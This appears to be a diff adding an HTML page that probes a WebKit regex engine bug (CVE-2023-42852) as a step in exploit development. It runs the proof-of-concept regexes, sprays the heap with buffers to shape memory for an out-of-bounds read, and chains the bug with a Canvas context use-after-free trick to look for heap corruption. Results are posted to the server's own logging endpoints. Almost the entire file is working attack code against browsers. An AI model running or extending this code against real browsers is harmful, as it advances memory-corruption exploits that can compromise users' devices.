@@ -1,0 +1,143 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S10</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:14px;margin-top:10px"></div>
+<script>
+function L(s){try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}}
+function S(s){document.getElementById("s").textContent=s;}
+
+function go(){
+document.getElementById("b").style.display="none";
+S("running...");
+L("=== S10: YARR regex CVE-2023-42852 ===");
+
+// Test 0: Check if /v flag is supported
+L("--- T0: /v flag support ---");
+try {
+  var r = new RegExp("[\\p{L}]", "v");
+  L("T0: /v flag supported");
+} catch(e) {
+  L("T0: /v flag NOT supported: " + e.message);
+  S("done - no /v flag");
+  L("=== S10 DONE ===");
+  return;
+}
+
+// Test 1: Original PoC - does it crash?
+L("--- T1: Original PoC /[\\q{|34||78}]*/v ---");
+try {
+  var re1 = new RegExp("[\\q{|34||78}]*", "v");
+  L("T1: regex created OK");
+  var m1 = re1.exec("1234");
+  L("T1: exec result: " + (m1 ? JSON.stringify(m1[0]) : "null"));
+  var m2 = re1.exec("");
+  L("T1: exec('') result: " + (m2 ? JSON.stringify(m2[0]) : "null"));
+  var m3 = "test1234test".match(re1);
+  L("T1: match result: " + (m3 ? JSON.stringify(m3) : "null"));
+} catch(e) {
+  L("T1: ERROR: " + e.message);
+}
+
+// Test 2: Empty \q{} alternatives
+L("--- T2: empty alternatives ---");
+try {
+  var re2 = new RegExp("[\\q{}]*", "v");
+  L("T2: /[\\q{}]*/v created");
+  var m = re2.exec("abc");
+  L("T2: exec: " + (m ? JSON.stringify(m[0]) : "null"));
+} catch(e) {
+  L("T2: ERROR: " + e.message);
+}
+
+// Test 3: Multiple empty alternatives (more sort comparisons)
+L("--- T3: many empty alternatives ---");
+try {
+  var re3 = new RegExp("[\\q{|||||||34||78||}]*", "v");
+  L("T3: regex created");
+  var m = re3.exec("3478");
+  L("T3: exec: " + (m ? JSON.stringify(m[0]) : "null"));
+} catch(e) {
+  L("T3: ERROR: " + e.message);
+}
+
+// Test 4: Heap spray before regex to control adjacent memory
+L("--- T4: heap-primed regex ---");
+try {
+  // Spray small vectors to fill free list
+  var spray = [];
+  for (var i = 0; i < 500; i++) {
+    spray.push(new ArrayBuffer(32));
+  }
+  // Now trigger the regex bug - OOB read might hit our spray
+  var re4 = new RegExp("[\\q{|34||78}]*", "v");
+  var m = re4.exec("3478");
+  L("T4: exec after spray: " + (m ? JSON.stringify(m[0]) : "null"));
+  spray = null;
+} catch(e) {
+  L("T4: ERROR: " + e.message);
+}
+
+// Test 5: Large class string set for sort UB
+L("--- T5: large class string set ---");
+try {
+  // Many alternatives with mixed empty/non-empty to trigger sort UB
+  var re5 = new RegExp("[\\q{|ab||cd||ef||gh||ij||kl||}]*", "v");
+  L("T5: regex created");
+  var m = re5.exec("abcdefghijkl");
+  L("T5: exec: " + (m ? JSON.stringify(m[0]) : "null"));
+} catch(e) {
+  L("T5: ERROR: " + e.message);
+}
+
+// Test 6: Try to observe corrupted sort output via match behavior
+L("--- T6: behavioral probe ---");
+try {
+  // The broken comparator might cause sort to produce wrong order
+  // which could cause regex to match unexpected strings
+  var testStrings = ["", "3", "4", "7", "8", "34", "78", "3478", "abc", "z"];
+  var re6 = new RegExp("[\\q{|34||78}]+", "v");
+  for (var i = 0; i < testStrings.length; i++) {
+    var m = re6.exec(testStrings[i]);
+    L("T6: '" + testStrings[i] + "' -> " + (m ? "'" + m[0] + "'" : "null"));
+  }
+} catch(e) {
+  L("T6: ERROR: " + e.message);
+}
+
+// Test 7: Cross-reference with Canvas UAF timing
+L("--- T7: regex + Canvas UAF ---");
+try {
+  var c = document.createElement("canvas");
+  c.width = 1; c.height = 1;
+  var d = null, o = {};
+  Object.defineProperty(o, "alpha", {
+    get: function() { d = c.getContext("2d"); return true; }
+  });
+  c.getContext("bitmaprenderer", o);
+  if (!d) { L("T7: no UAF"); } else {
+    L("T7: UAF ok");
+    d.lineWidth = 1337.5;
+
+    // Trigger regex bug - might corrupt heap near freed Canvas2D
+    var re7 = new RegExp("[\\q{|34||78}]*", "v");
+    re7.exec("test");
+
+    var lw = d.lineWidth;
+    L("T7: lineWidth after regex = " + lw);
+    if (lw !== 1337.5) {
+      L("T7: *** lineWidth CHANGED! heap corruption? ***");
+    }
+  }
+} catch(e) {
+  L("T7: ERROR: " + e.message);
+}
+
+S("done");
+L("=== S10 DONE ===");
+try{var x=new XMLHttpRequest();x.open("POST","/report",false);x.setRequestHeader("Content-Type","application/json");x.send('{"type":"s10"}');}catch(e){}
+}
+</script>
+</body>
+</html>
